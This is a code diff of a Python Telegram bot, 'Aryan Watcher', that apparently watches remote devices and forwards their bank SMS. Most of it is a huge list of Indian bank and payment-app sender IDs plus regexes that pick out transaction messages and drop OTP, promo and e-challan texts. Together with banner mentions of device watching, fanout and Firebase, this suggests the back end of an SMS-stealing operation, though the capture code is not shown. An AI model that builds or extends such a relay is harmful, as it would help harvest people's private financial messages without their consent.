@@ -1,8 +1,8 @@
 """
 ╔══════════════════════════════════════════════╗
-║   ARYAN WATCHER  v5.1 (FINAL)                ║
-║   Device Info · Watch · Supervisor Fanout    ║
-║   10k Optimized · New Premium Emoji          ║
+║   ARYAN WATCHER  v5.2 (FINAL)                ║
+║   Backup · Restore · Watch · Forward-Add     ║
+║   Auto-Dead Firebase · 10k Optimized         ║
 ║   Developed by @Aryan_babu99 (Aryan Babu)    ║
 ╚══════════════════════════════════════════════╝
 pip install aiogram==3.17.0 aiohttp>=3.10.0 uvloop orjson
@@ -18,7 +18,7 @@ from aiohttp import web
 from aiogram import Bot, Dispatcher, F, Router
 from aiogram.types import (
     Message, CallbackQuery, ReplyKeyboardMarkup, KeyboardButton,
-    InlineKeyboardMarkup, InlineKeyboardButton, FSInputFile,
+    InlineKeyboardMarkup, InlineKeyboardButton, FSInputFile, MessageOriginChannel,
 )
 from aiogram.filters import Command
 from aiogram.fsm.context import FSMContext
@@ -55,10 +55,9 @@ FORCE_CH_LINK  = "https://t.me/CIPHER889988"
 DATA_FILE      = "bot_data.json"
 
 DEDUP_WINDOW     = 60
-DEVICE_CACHE_TTL = 3600  # 1 hour
+DEVICE_CACHE_TTL = 3600
 ADMINS = {OWNER_ID, ADMIN_ID}
-
-_BOT_USERNAME = None  # set at startup
+_BOT_USERNAME = None
 
 # ══════════════════════════════════════════════
 #  CUSTOM EMOJI IDs
@@ -77,14 +76,12 @@ E_DIAMOND     = "6235628846855492222"
 E_ROCKET      = "6235572922086331108"
 E_CLOCK       = "6111493206690499107"
 E_CROSS       = "6235717714023814969"
-
-# NEW PREMIUM EMOJI (user provided)
-E_BOLT  = "5456140674028019486"   # ⚡️
-E_CALL  = "5453965363286925977"   # 📞
-E_GLOBE = "4956560549287560231"   # 🌐
-E_PHONE = "6303247789761497187"   # 📱
-E_BANK  = "6302990448206022613"   # 🏦
-E_MONEY = "4958926882994127612"   # 💰
+E_BOLT  = "5456140674028019486"
+E_CALL  = "5453965363286925977"
+E_GLOBE = "4956560549287560231"
+E_PHONE = "6303247789761497187"
+E_BANK  = "6302990448206022613"
+E_MONEY = "4958926882994127612"
 
 def e(eid, fallback="🔥"):
     return f'<tg-emoji emoji-id="{eid}">{fallback}</tg-emoji>'
@@ -100,21 +97,12 @@ def collapse_footer():
         "</blockquote>"
     )
 
-# ══════════════════════════════════════════════
-#  EMOJI MAP (replace emoji in bank SMS body)
-# ══════════════════════════════════════════════
 EMOJI_MAP = {
-    "⚡":  E_BOLT,
-    "⚡️": E_BOLT,
-    "📞":  E_CALL,
-    "🌐":  E_GLOBE,
-    "📱":  E_PHONE,
-    "🏦":  E_BANK,
-    "💰":  E_MONEY,
+    "⚡": E_BOLT, "⚡️": E_BOLT, "📞": E_CALL, "🌐": E_GLOBE,
+    "📱": E_PHONE, "🏦": E_BANK, "💰": E_MONEY,
 }
 
 def replace_emojis_body(body_text):
-    """Returns (html_str, has_any_emoji)."""
     escaped = html.escape(body_text)
     has_emoji = False
     for em, cid in EMOJI_MAP.items():
@@ -124,198 +112,132 @@ def replace_emojis_body(body_text):
     return escaped, has_emoji
 
 # ══════════════════════════════════════════════
-#  BANK SENDERS — ONLY BANKS + BANKING APPS
-#  (insurance, mutual funds, government, market removed)
+#  BANK SENDERS (only banks + banking apps)
 # ══════════════════════════════════════════════
 BANK_SENDERS = {
-    # PUBLIC SECTOR BANKS
-    "SBIBNK", "SBIPSG", "SBIINB", "SBINNN", "SBINOT", "SBIOTP",
-    "SBICRD", "SBIOLA", "MYSBIC", "SBICGV", "GOSBIC", "SBICHR",
-    "SBIUPI", "SBISMS", "SBIALR", "SBITXN", "SBI", "SBICARD",
-    "PNBSMS", "PNBBNK", "PNBOTP", "PNBUPI", "PNBTXN", "PNBALR", "PUNB",
-    "PUNBOTP", "PUNBTXN", "PUNBUPI",
-    "BOBTXN", "BOBMSG", "BARBSM", "BOBOTP", "BOBTRE", "BOBCRD",
-    "BOBFSL", "BOBSCF", "BOBCRM", "BOBBIZ", "BOBUPI", "BOBCMS",
-    "BOBFRM", "BOBALR", "BOBSMS", "BARB", "BARBOTP", "BARBTXN",
-    "CANBNK", "CNRBNK", "CANOTP", "CANUPI", "CANTXN", "CANALR",
-    "CNRB", "CNRBOTP", "CNRBTXN", "CNRBUPI",
-    "INDBNK", "INDBKS", "INDOTP", "INDUPI", "INDTXN", "INDALR",
-    "UCOBNK", "UCOOTP", "UCOUPI", "UCOTXN", "UCOALR", "UTBI",
-    "UTBIOTP", "UTBITXN",
-    "IABORB", "IOBSMS", "IOBOTP", "IOBUPI", "IOBTXN", "IOBALR",
-    "IOBA", "IOBAOTP", "IOBATXN",
-    "ABORBI", "BOISML", "BOIINT", "BOINJG", "BOIVKG", "BOIJGB",
-    "BOIOTP", "BOIUPI", "BOITXN", "BOIALR", "BKID", "BKIDOTP",
-    "UNIONB", "UBISMS", "UNIONOTP", "UNIONUPI", "UNIONTXN", "UNIONALR",
-    "UBIN", "UBINOTP", "UBINTXN", "UBINUPI",
-    "CENTBK", "CENTOTP", "CENTUPI", "CENTTXN", "CENTALR", "CBOL", "CBI",
-    "IDBIBK", "IDBI", "IDBIOTP", "IDBIUPI", "IDBITXN", "IDBIALR",
-    "IBKL", "IBKLOTP", "IBKLTXN",
-    "PSBSMS", "PSBBNK", "PSBOTP", "PSBUPI", "PSBTXN", "PSIB",
-    "PSIBOTP", "PSIBTXN",
-    "MAHB", "MAHBSMS", "MAHBOTP", "MAHBUPI", "MAHBTXN",
-    # PRIVATE BANKS
-    "HDFCBK", "HDFCBN", "HDFCOTP", "HDFCUPI", "HDFCTXN", "HDFCALR",
-    "HDFCCR", "HDFCFS", "HDFC", "HDFCBKOTP",
-    "ICICIB", "ICICIBK", "ICICIT", "ICICIOTP", "ICICIUPI", "ICICITXN",
-    "ICICIALR", "ICICICR",
-    "AXISBK", "AXIS", "AXISOTP", "AXISUPI", "AXISTXN", "AXISALR",
-    "AXISCR",
-    "KOTAKB", "KOTAKS", "KOTAKOTP", "KOTAKUPI", "KOTAKTXN", "KOTAKALR",
-    "KOTAKCR", "KKBK", "KKBKOTP", "KKBKTXN", "KKBKUPI",
-    "YESBNK", "YESBK", "YESOTP", "YESUPI", "YESTXN", "YESALR",
-    "YESB", "YESBOTP", "YESBTXN",
-    "IDFCFB", "IDFCBK", "IDFCTS", "IDFSIT", "IDFCOTP", "IDFCUPI",
-    "IDFCTXN", "IDFCALR", "IDFB", "IDFBOTP", "IDFBTXN",
-    "FDRLBN", "FEDBK", "FEDOTP", "FEDUPI", "FEDTXN", "FEDALR",
-    "FDRL", "FDRLOTP", "FDRLTXN",
-    "INDUSB", "INDB", "INDUSOTP", "INDUSUPI", "INDUSALR",
-    "JANABN", "JANAOTP", "JANAUPI", "JANATXN",
-    "RBLBNK", "RBLOTP", "RBLUPI", "RBLTXN", "RBL", "RATN", "RATNOTP",
-    "DLXB", "DHANLAXMI", "DLXBOTP",
-    "KVBL", "KVBOTP", "KVBUPI", "KVBTXN", "KVB",
-    "SIBANK", "SIBSMS", "SIBOTP", "SIBUPI", "SIBTXN", "SIBL", "SIB",
-    "KTKBNK", "KARB", "KTKOTP", "KTKUPI", "KTKTXN",
-    "CIUB", "CIUBOTP", "CIUBUPI", "CIUBTXN", "CUB", "CUBOTP",
-    "CSBK", "CSBOTP", "CSBUPI", "CSBBNK", "CSBALR",
-    "NTBL", "NAINITAL", "DBSBNK", "DBSOTP", "DBSUPI",
-    "BANDHN", "BANDHAN", "BANDOTP", "BANDUPI", "BANDH",
-    "DCBANK", "DCBBNK", "DCBOTP", "DCBUPI", "DCBTXN", "DCBL", "DCBLOTP",
-    "CITIBK", "CITIOTP", "CITIUPI", "HSBCIN", "HSBCOTP", "HSBCUPI",
-    "SCBANK", "SCBOTP", "SCBUPI", "DBOTP", "DBUPI",
-    "BARCLY", "BARCLAYS",
-    # SMALL FINANCE BANKS
-    "AUBANK", "AUBL", "AUOTP", "AUUPI", "AUTXN", "AUBLOTP", "AUBLTXN",
-    "UJJIVAN", "UJJIVN", "UJJOTP", "UJJUPI", "UJJIVNOTP",
-    "EQUITAS", "EQOTP", "EQUPI", "EQUTS", "EQUTSOTP",
-    "SURYODAY", "SSFBNK", "SRYLTD", "SURYAOTP", "SURYAUPI",
-    "SURYOD", "SURYOOTP",
-    "UTKARSH", "UTKOTP", "UTKUPI", "UTKS", "UTKSOTP",
-    "ESAF", "ESAFOTP", "ESAFUPI", "ESAFB", "ESAFBOTP",
-    "CAPITAL", "CAPSFB", "CAPOTP", "CAPUPI", "CAPSFBOTP",
-    "FINCARE", "FINCAR", "FINOTP", "FSNBK", "FSNBKOTP", "FSFB", "FSFBANK",
-    # PAYMENT BANKS
-    "PAYTM", "PAYTMB", "PAYTMOTP", "PAYTMUPI", "PAYTMNB", "PAYTMTXN",
-    "AIRBNK", "AIRPOTP", "AIRUPI", "AIRTXN", "AIRBNKOTP",
-    "JIOBKS", "JIOOTP", "JIOUPI", "JIOTXN", "JIOBKSOTP",
-    "IPPBNK", "IPPBOTP", "IPPBUPI", "IPPB", "IPPBTXN",
-    "NSDLPB", "NSDLOTP", "NSDLTXN", "FINOPB", "FINO", "FINOOTP", "FINOTXN",
-    "ADITYAPB", "APBOTP",
-    # WALLETS / FINTECH
-    "ONECRD", "SLICEP", "LAZPAY", "JUPBNK", "CREDCP", "JUSBNK",
-    "BHIMAP", "BHIM", "BHIMOTP", "PHONEPE", "PHONEP", "PPEOTP",
-    "GPAY", "GOOGLEPAY", "GPAYOTP", "AMZPAY", "AMAZONPAY", "AMZOTP",
-    "MOBIKWIK", "MOBIK", "MOBIOTP", "FREECHARGE", "FREECH", "FCOTP",
-    "RAZORPAY", "RAZOR", "RZPOTP", "PAYU", "PAYUOTP",
-    "CCAVENUE", "CCAOTP", "BILLDESK", "BILLOTP", "CASHFREE", "CSHFRE", "CFOTP",
-    "OLAMONEY", "OLAOTP", "UBERPAY", "UBEROTP", "SIMPLE", "SIMPLEOTP",
-    "CRED", "CREDOTP", "POPCLUB", "POPOTP", "DREAMPLUG", "DREAMOTP",
-    "MONEYVIEW", "MONEYOTP",
-    # NBFCs
-    "BAJAJF", "BAJAJ", "BAJOTP", "BAJFIN", "BAJAJFS", "BAJFS", "BAJALR",
-    "BAJAJHFL", "BAJHL", "BHLOTP", "CHOFIN", "CHOLA", "CHOLOTP",
-    "MUTHUT", "MUTFIN", "MUTHOTP", "MUTMOTP", "MCSLTD", "MCSOTP",
-    "HDBFSL", "HDBOTP", "SATINC", "SATIN", "SATOTP",
-    "CREDLA", "CREDILA", "CREDOTP", "MHOFIN", "MANAPPURAM", "MANOTP",
-    "HEROFI", "HEROFC", "HEROOTP", "MMTRIP", "MMTOTP",
-    "ABCINV", "ABCMONEY", "ABCOTP", "KOTAKS", "KOTSEC", "KSOTP",
-    "TATACAP", "TATCAP", "TATOTP", "SHRIRAM", "SHRIFIN", "SHRMOTP",
-    "LNTFIN", "LNTF", "LNTOTP", "PNBHFL", "PNBH", "PNBHOTP",
-    "LICHFL", "LICHF", "LICOTP", "HDFCHFL", "HDFCH", "HDFOTP",
-    "ICICIHFL", "ICICIH", "ICIHOTP", "SBINBFC", "SBIHFC", "SBFOTP",
-    "PIRAMAL", "PIRM", "PIRMOTP", "ADITYA", "ABCL", "ABCLOTP",
-    "TATA", "TATAC", "TATOTP", "MAHINDRA", "MAHIND", "MAHOTP",
-    "TRACTOR", "TMF", "TMFOTP", "UGRO", "UGROOTP", "CAPRIF", "CAPRI", "CAPROTP",
-    "INCRED", "INCREDOTP", "LENDINGK", "LENDOTP", "OFBUSINESS", "OFB", "OFBOTP",
-    "INDIASHL", "ISHL", "ISHLOTP", "RELIANCE", "RCL", "RCLOTP",
-    "INDOSTAR", "INDOST", "INDOTP", "PIRAMALH", "PIRHFL", "PIRHOTP",
-    "ADANIF", "ADNFOTP", "JIOFIN", "JIOF", "JIOFOTP",
-    # CREDIT CARDS
-    "SBICRD", "SBICGV", "SBICHR", "SBICARD", "HDFCCR", "HDFCCRD",
-    "ICICICR", "ICICICRD", "AXISCR", "AXISCRD", "KOTAKCR", "KOTAKCRD",
-    "YESCR", "YESCRD", "IDFCCR", "IDFCCRD", "AMEX", "AMEXOTP",
-    "CITICR", "SCBCR", "RBLCR", "FEDCR", "BOBCRD", "BOBFSL",
-    # CO-OP / RRB
-    "SRCB", "BCBM", "TJSB", "TJSBNK", "TJSBIB", "TJSBPM", "TJSBSB",
-    "COSMOS", "COSMOSB", "COSB", "NKGSBK", "NKGSB", "MSBLPN",
-    "SDCCBK", "BCUBHO", "SVCB", "SVCX", "SVSX", "KJSB",
-    "ABHY", "ABHYUDAYA", "AMDN", "AHMEDNAGAR", "AJHC", "ALMORA", "AUCB",
-    "BARB", "BGBX", "BMSX", "BMBL", "KDIX",
-    "SULX", "SUNB", "SUMX", "SUTB", "SSLX", "UNSX",
-    "BNBX", "BNCX", "BNSX", "BSBX", "BKCX", "BJUX", "BKXS", "BKDN",
-    "DCB", "DCBBNK", "DCBANK", "NKB", "NKBOTP",
-    "PATS", "PATAN", "PATANB", "RSCB", "RSCBOTP",
-    "SMCBLT", "SMCBL", "SMCBOTP", "SDCCOTP",
-    "VARA", "VARACHHA", "VARAOTP", "VASB", "VASAI", "VASAOTP",
-    "VSB", "VIJAYA", "VSBOTP", "YAVATMAL", "YAV", "YAVOTP",
-    "ZILA", "ZILAOTP", "AKOLAOTP", "AMR", "AMROTP", "ANDB", "ANDBOTP",
-    "APNAB", "APNAOTP", "BNSOTP", "BHANDOTP", "BCBMOTP", "BJUXOTP",
-    "BNBXOTP", "CHITOTP", "CITZOTP", "DEOGOTP", "DOMBOTP",
-    "GANESHOTP", "GOKAKOTP", "HPSCB", "HPSOTP", "IDUKOTP", "INDOREOTP",
-    "JALGOTP", "JKBANK", "JKOTP", "JANATAOTP",
-    "KALYOTP", "KANARAOTP", "KARADOTP", "KERALAOTP",
-    "KOLHOTP", "KOTAOTP", "LATUROTP", "MADHOTP", "MSBLOTP",
-    "MALKOTP", "MANDOTP", "MANJOTP", "MEHSOTP", "MOTIOTP",
-    "NAGOTP", "NAGPOTP", "NANDOTP", "NASHOTP", "NILKOTP",
-    "NIRMOTP", "NUTANOTP", "PANDOTP", "PARBOTP", "PIMPOTP",
-    "PUNEOTP", "RAJKOTP", "RATNOTP", "SANGOTP", "SANGLOTP",
-    "SATARAOTP", "SHIVOTP", "SHREEOTP", "SOLAOTP", "SURATOTP",
-    "THANEOTP", "TIRUOTP", "UDGIOTP", "UNAOTP",
-    "VARDOTP", "VIJAYOTP", "VISHOTP", "WARDHAOTP",
-    "BGBOTP", "BGBUPI", "BARODAUP", "BARUPOTP",
-    "KGB", "KGBOTP", "KGBUPI", "JRGB", "JRGBOTP",
-    "MPGB", "MPGBOTP", "APGB", "APGBOTP", "TSGB", "TSGBOTP",
-    "JHGB", "JHGBOTP", "UKGB", "UKGBOTP", "HPGB", "HPGBOTP",
-    "PBGB", "PBGBOTP", "HGB", "HGBOTP", "UPGB", "UPGBOTP",
-    "BRGB", "BRGBOTP", "WBGB", "WBGBOTP", "ORGB", "ORGBOTP",
-    "ASGB", "ASGBOTP", "MEGB", "MEGBOTP", "NAGB", "NAGBOTP",
-    "MIZGB", "MIZGBOTP", "TRGB", "TRGBOTP", "SKGB", "SKGBOTP",
-    "JKGB", "JKGBOTP", "CGGB", "CGGBOTP", "GGB", "GGBOTP",
-    "JGB", "JGBOTP", "SGB", "SGBOTP", "VGB", "VGBOTP",
-    "DGB", "DGBOTP",
-    # PAYMENT NETWORKS (for UPI/NEFT transaction SMS)
-    "NPCI", "NPCIOTP", "NPCIUPI", "UPI", "UPIOTP", "UPITXN",
-    "IMPS", "IMPSOTP", "IMPSTXN", "NEFT", "NEFTOTP", "NEFTTXN",
-    "RTGS", "RTGSOTP", "RTGSTXN", "BHARATQR", "BHARATBILL",
-    "AEPS", "AEPSOTP",
+    "SBIBNK","SBIPSG","SBIINB","SBINNN","SBINOT","SBIOTP","SBICRD","SBIOLA","MYSBIC",
+    "SBICGV","GOSBIC","SBICHR","SBIUPI","SBISMS","SBIALR","SBITXN","SBI","SBICARD",
+    "PNBSMS","PNBBNK","PNBOTP","PNBUPI","PNBTXN","PNBALR","PUNB","PUNBOTP","PUNBTXN","PUNBUPI",
+    "BOBTXN","BOBMSG","BARBSM","BOBOTP","BOBTRE","BOBCRD","BOBFSL","BOBSCF","BOBCRM",
+    "BOBBIZ","BOBUPI","BOBCMS","BOBFRM","BOBALR","BOBSMS","BARB","BARBOTP","BARBTXN",
+    "CANBNK","CNRBNK","CANOTP","CANUPI","CANTXN","CANALR","CNRB","CNRBOTP","CNRBTXN","CNRBUPI",
+    "INDBNK","INDBKS","INDOTP","INDUPI","INDTXN","INDALR",
+    "UCOBNK","UCOOTP","UCOUPI","UCOTXN","UCOALR","UTBI","UTBIOTP","UTBITXN",
+    "IABORB","IOBSMS","IOBOTP","IOBUPI","IOBTXN","IOBALR","IOBA","IOBAOTP","IOBATXN",
+    "ABORBI","BOISML","BOIINT","BOINJG","BOIVKG","BOIJGB","BOIOTP","BOIUPI","BOITXN","BOIALR","BKID","BKIDOTP",
+    "UNIONB","UBISMS","UNIONOTP","UNIONUPI","UNIONTXN","UNIONALR","UBIN","UBINOTP","UBINTXN","UBINUPI",
+    "CENTBK","CENTOTP","CENTUPI","CENTTXN","CENTALR","CBOL","CBI",
+    "IDBIBK","IDBI","IDBIOTP","IDBIUPI","IDBITXN","IDBIALR","IBKL","IBKLOTP","IBKLTXN",
+    "PSBSMS","PSBBNK","PSBOTP","PSBUPI","PSBTXN","PSIB","PSIBOTP","PSIBTXN",
+    "MAHB","MAHBSMS","MAHBOTP","MAHBUPI","MAHBTXN",
+    "HDFCBK","HDFCBN","HDFCOTP","HDFCUPI","HDFCTXN","HDFCALR","HDFCCR","HDFCFS","HDFC","HDFCBKOTP",
+    "ICICIB","ICICIBK","ICICIT","ICICIOTP","ICICIUPI","ICICITXN","ICICIALR","ICICICR",
+    "AXISBK","AXIS","AXISOTP","AXISUPI","AXISTXN","AXISALR","AXISCR",
+    "KOTAKB","KOTAKS","KOTAKOTP","KOTAKUPI","KOTAKTXN","KOTAKALR","KOTAKCR",
+    "KKBK","KKBKOTP","KKBKTXN","KKBKUPI",
+    "YESBNK","YESBK","YESOTP","YESUPI","YESTXN","YESALR","YESB","YESBOTP","YESBTXN",
+    "IDFCFB","IDFCBK","IDFCTS","IDFSIT","IDFCOTP","IDFCUPI","IDFCTXN","IDFCALR","IDFB","IDFBOTP","IDFBTXN",
+    "FDRLBN","FEDBK","FEDOTP","FEDUPI","FEDTXN","FEDALR","FDRL","FDRLOTP","FDRLTXN",
+    "INDUSB","INDB","INDUSOTP","INDUSUPI","INDUSALR",
+    "JANABN","JANAOTP","JANAUPI","JANATXN",
+    "RBLBNK","RBLOTP","RBLUPI","RBLTXN","RBL","RATN","RATNOTP",
+    "DLXB","DHANLAXMI","DLXBOTP","KVBL","KVBOTP","KVBUPI","KVBTXN","KVB",
+    "SIBANK","SIBSMS","SIBOTP","SIBUPI","SIBTXN","SIBL","SIB",
+    "KTKBNK","KARB","KTKOTP","KTKUPI","KTKTXN","CIUB","CIUBOTP","CIUBUPI","CIUBTXN","CUB","CUBOTP",
+    "CSBK","CSBOTP","CSBUPI","CSBBNK","CSBALR","NTBL","NAINITAL",
+    "DBSBNK","DBSOTP","DBSUPI","BANDHN","BANDHAN","BANDOTP","BANDUPI","BANDH",
+    "DCBANK","DCBBNK","DCBOTP","DCBUPI","DCBTXN","DCBL","DCBLOTP",
+    "CITIBK","CITIOTP","CITIUPI","HSBCIN","HSBCOTP","HSBCUPI","SCBANK","SCBOTP","SCBUPI",
+    "DBOTP","DBUPI","BARCLY","BARCLAYS",
+    "AUBANK","AUBL","AUOTP","AUUPI","AUTXN","AUBLOTP","AUBLTXN",
+    "UJJIVAN","UJJIVN","UJJOTP","UJJUPI","UJJIVNOTP",
+    "EQUITAS","EQOTP","EQUPI","EQUTS","EQUTSOTP",
+    "SURYODAY","SSFBNK","SRYLTD","SURYAOTP","SURYAUPI","SURYOD","SURYOOTP",
+    "UTKARSH","UTKOTP","UTKUPI","UTKS","UTKSOTP",
+    "ESAF","ESAFOTP","ESAFUPI","ESAFB","ESAFBOTP",
+    "CAPITAL","CAPSFB","CAPOTP","CAPUPI","CAPSFBOTP",
+    "FINCARE","FINCAR","FINOTP","FSNBK","FSNBKOTP","FSFB","FSFBANK",
+    "PAYTM","PAYTMB","PAYTMOTP","PAYTMUPI","PAYTMNB","PAYTMTXN",
+    "AIRBNK","AIRPOTP","AIRUPI","AIRTXN","AIRBNKOTP",
+    "JIOBKS","JIOOTP","JIOUPI","JIOTXN","JIOBKSOTP",
+    "IPPBNK","IPPBOTP","IPPBUPI","IPPB","IPPBTXN",
+    "NSDLPB","NSDLOTP","NSDLTXN","FINOPB","FINO","FINOOTP","FINOTXN","ADITYAPB","APBOTP",
+    "ONECRD","SLICEP","LAZPAY","JUPBNK","CREDCP","JUSBNK",
+    "BHIMAP","BHIM","BHIMOTP","PHONEPE","PHONEP","PPEOTP",
+    "GPAY","GOOGLEPAY","GPAYOTP","AMZPAY","AMAZONPAY","AMZOTP",
+    "MOBIKWIK","MOBIK","MOBIOTP","FREECHARGE","FREECH","FCOTP",
+    "RAZORPAY","RAZOR","RZPOTP","PAYU","PAYUOTP","CCAVENUE","CCAOTP",
+    "BILLDESK","BILLOTP","CASHFREE","CSHFRE","CFOTP",
+    "OLAMONEY","OLAOTP","UBERPAY","UBEROTP","SIMPLE","SIMPLEOTP",
+    "CRED","CREDOTP","POPCLUB","POPOTP","DREAMPLUG","DREAMOTP","MONEYVIEW","MONEYOTP",
+    "BAJAJF","BAJAJ","BAJOTP","BAJFIN","BAJAJFS","BAJFS","BAJALR","BAJAJHFL","BAJHL","BHLOTP",
+    "CHOFIN","CHOLA","CHOLOTP","MUTHUT","MUTFIN","MUTHOTP","MUTMOTP","MCSLTD","MCSOTP",
+    "HDBFSL","HDBOTP","SATINC","SATIN","SATOTP","CREDLA","CREDILA","CREDOTP",
+    "MHOFIN","MANAPPURAM","MANOTP","HEROFI","HEROFC","HEROOTP","MMTRIP","MMTOTP",
+    "ABCINV","ABCMONEY","ABCOTP","KOTAKS","KOTSEC","KSOTP",
+    "TATACAP","TATCAP","TATOTP","SHRIRAM","SHRIFIN","SHRMOTP","LNTFIN","LNTF","LNTOTP",
+    "PNBHFL","PNBH","PNBHOTP","LICHFL","LICHF","LICOTP","HDFCHFL","HDFCH","HDFOTP",
+    "ICICIHFL","ICICIH","ICIHOTP","SBINBFC","SBIHFC","SBFOTP",
+    "PIRAMAL","PIRM","PIRMOTP","ADITYA","ABCL","ABCLOTP","TATA","TATAC","TATOTP",
+    "MAHINDRA","MAHIND","MAHOTP","TRACTOR","TMF","TMFOTP","UGRO","UGROOTP",
+    "CAPRIF","CAPRI","CAPROTP","INCRED","INCREDOTP","LENDINGK","LENDOTP",
+    "OFBUSINESS","OFB","OFBOTP","INDIASHL","ISHL","ISHLOTP",
+    "RELIANCE","RCL","RCLOTP","INDOSTAR","INDOST","INDOTP",
+    "PIRAMALH","PIRHFL","PIRHOTP","ADANIF","ADNFOTP","JIOFIN","JIOF","JIOFOTP",
+    "SBICRD","SBICGV","SBICHR","SBICARD","HDFCCR","HDFCCRD","ICICICR","ICICICRD",
+    "AXISCR","AXISCRD","KOTAKCR","KOTAKCRD","YESCR","YESCRD","IDFCCR","IDFCCRD",
+    "AMEX","AMEXOTP","CITICR","SCBCR","RBLCR","FEDCR","BOBCRD","BOBFSL",
+    "SRCB","BCBM","TJSB","TJSBNK","TJSBIB","TJSBPM","TJSBSB","COSMOS","COSMOSB","COSB",
+    "NKGSBK","NKGSB","MSBLPN","SDCCBK","BCUBHO","SVCB","SVCX","SVSX","KJSB",
+    "ABHY","ABHYUDAYA","AMDN","AHMEDNAGAR","AJHC","ALMORA","AUCB","BARB","BGBX","BMSX",
+    "BMBL","KDIX","SULX","SUNB","SUMX","SUTB","SSLX","UNSX",
+    "BNBX","BNCX","BNSX","BSBX","BKCX","BJUX","BKXS","BKDN",
+    "DCB","DCBBNK","DCBANK","NKB","NKBOTP","PATS","PATAN","PATANB","RSCB","RSCBOTP",
+    "SMCBLT","SMCBL","SMCBOTP","SDCCOTP","VARA","VARACHHA","VARAOTP","VASB","VASAI","VASAOTP",
+    "VSB","VIJAYA","VSBOTP","YAVATMAL","YAV","YAVOTP","ZILA","ZILAOTP",
+    "AKOLAOTP","AMR","AMROTP","ANDB","ANDBOTP","APNAB","APNAOTP","BNSOTP","BHANDOTP",
+    "BCBMOTP","BJUXOTP","BNBXOTP","CHITOTP","CITZOTP","DEOGOTP","DOMBOTP",
+    "GANESHOTP","GOKAKOTP","HPSCB","HPSOTP","IDUKOTP","INDOREOTP","JALGOTP",
+    "JKBANK","JKOTP","JANATAOTP","KALYOTP","KANARAOTP","KARADOTP","KERALAOTP",
+    "KOLHOTP","KOTAOTP","LATUROTP","MADHOTP","MSBLOTP","MALKOTP","MANDOTP",
+    "MANJOTP","MEHSOTP","MOTIOTP","NAGOTP","NAGPOTP","NANDOTP","NASHOTP",
+    "NILKOTP","NIRMOTP","NUTANOTP","PANDOTP","PARBOTP","PIMPOTP","PUNEOTP",
+    "RAJKOTP","RATNOTP","SANGOTP","SANGLOTP","SATARAOTP","SHIVOTP","SHREEOTP",
+    "SOLAOTP","SURATOTP","THANEOTP","TIRUOTP","UDGIOTP","UNAOTP",
+    "VARDOTP","VIJAYOTP","VISHOTP","WARDHAOTP",
+    "BGBOTP","BGBUPI","BARODAUP","BARUPOTP","KGB","KGBOTP","KGBUPI","JRGB","JRGBOTP",
+    "MPGB","MPGBOTP","APGB","APGBOTP","TSGB","TSGBOTP","JHGB","JHGBOTP","UKGB","UKGBOTP",
+    "HPGB","HPGBOTP","PBGB","PBGBOTP","HGB","HGBOTP","UPGB","UPGBOTP",
+    "BRGB","BRGBOTP","WBGB","WBGBOTP","ORGB","ORGBOTP","ASGB","ASGBOTP",
+    "MEGB","MEGBOTP","NAGB","NAGBOTP","MIZGB","MIZGBOTP","TRGB","TRGBOTP",
+    "SKGB","SKGBOTP","JKGB","JKGBOTP","CGGB","CGGBOTP","GGB","GGBOTP",
+    "JGB","JGBOTP","SGB","SGBOTP","VGB","VGBOTP","DGB","DGBOTP",
+    "NPCI","NPCIOTP","NPCIUPI","UPI","UPIOTP","UPITXN","IMPS","IMPSOTP","IMPSTXN",
+    "NEFT","NEFTOTP","NEFTTXN","RTGS","RTGSOTP","RTGSTXN","BHARATQR","BHARATBILL",
+    "AEPS","AEPSOTP",
 }
 
-# ══════════════════════════════════════════════
-#  STRONG BANK KEYWORDS (auto-learn body check)
-# ══════════════════════════════════════════════
 STRONG_BANK_KW = re.compile(
-    r"(?:debited|credited|"
-    r"a/c\s*(?:no\.?|num|xx|x\*|\*+|account)|"
-    r"account\s*(?:no\.?|num|xx|\*+)|"
-    r"avail\s*bal|available\s*bal|closing\s*bal|total\s*bal|clr\s*bal|"
-    r"txn\s*(?:id|no|ref|date)|"
-    r"transaction\s*(?:id|no|ref)|"
-    r"utr\s*(?:no|id)?|rrn\s*(?:no)?|"
-    r"ref\s*(?:no|id|num)|"
-    r"neft\s*(?:txn|ref)|imps\s*(?:txn|ref)|rtgs\s*(?:txn|ref)|"
-    r"upi\s*(?:txn|ref|id))",
-    re.I,
-)
+    r"(?:debited|credited|a/c\s*(?:no\.?|num|xx|x\*|\*+|account)|"
+    r"account\s*(?:no\.?|num|xx|\*+)|avail\s*bal|available\s*bal|"
+    r"closing\s*bal|total\s*bal|clr\s*bal|txn\s*(?:id|no|ref|date)|"
+    r"transaction\s*(?:id|no|ref)|utr\s*(?:no|id)?|rrn\s*(?:no)?|"
+    r"ref\s*(?:no|id|num)|neft\s*(?:txn|ref)|imps\s*(?:txn|ref)|"
+    r"rtgs\s*(?:txn|ref)|upi\s*(?:txn|ref|id))", re.I)
 
 REJECT_KW = re.compile(
     r"(?:otp|one.?time|verification code|promo|cashback offer|offer|discount|"
     r"login|new login|shipped|delivered|order|bill due|statement|"
-    r"congratulations|prize|free|win|claim|"
-    r"challan|e.?challan|vehicle|rto|morTH|paynow|traffic|violation|"
-    r"red light|jumping|fined|parivahan|vaahan|"
-    r"check status|nxt.?gen|nxtpio|pages\.dev|bit\.ly|tinyurl|"
-    r"traffic police|police|gj\d{2}|gj\d{2}[a-z]{2}\d{4})",
-    re.I,
-)
+    r"congratulations|prize|free|win|claim|challan|e.?challan|vehicle|"
+    r"rto|morTH|paynow|traffic|violation|red light|jumping|fined|parivahan|"
+    r"vaahan|check status|nxt.?gen|nxtpio|pages\.dev|bit\.ly|tinyurl|"
+    r"traffic police|police|gj\d{2}|gj\d{2}[a-z]{2}\d{4})", re.I)
 
 NON_BANK_DLT = {
-    "AMZN", "AMAZON", "FLPKRT", "SWIGGY", "ZOMATO", "UBER", "OLA",
-    "MYNTRA", "AJIO", "NYKAA", "MEESHO", "IRCTC", "DMART",
-    "BIGBAS", "DOMINO", "PIZZAH", "KFCIN", "MCD",
-    "VODAFN", "AIRTEL", "JIOINF", "MTNL", "BSNL",
-    "TATACL", "RELIAN", "CROMA",
-    "GOOGL", "GOOGLE", "TWITTR", "FACEBOOK", "INSTA", "WHATSAPP",
-    "LINKDN", "SNAPCHAT", "TELEGR",
+    "AMZN","AMAZON","FLPKRT","SWIGGY","ZOMATO","UBER","OLA","MYNTRA","AJIO",
+    "NYKAA","MEESHO","IRCTC","DMART","BIGBAS","DOMINO","PIZZAH","KFCIN","MCD",
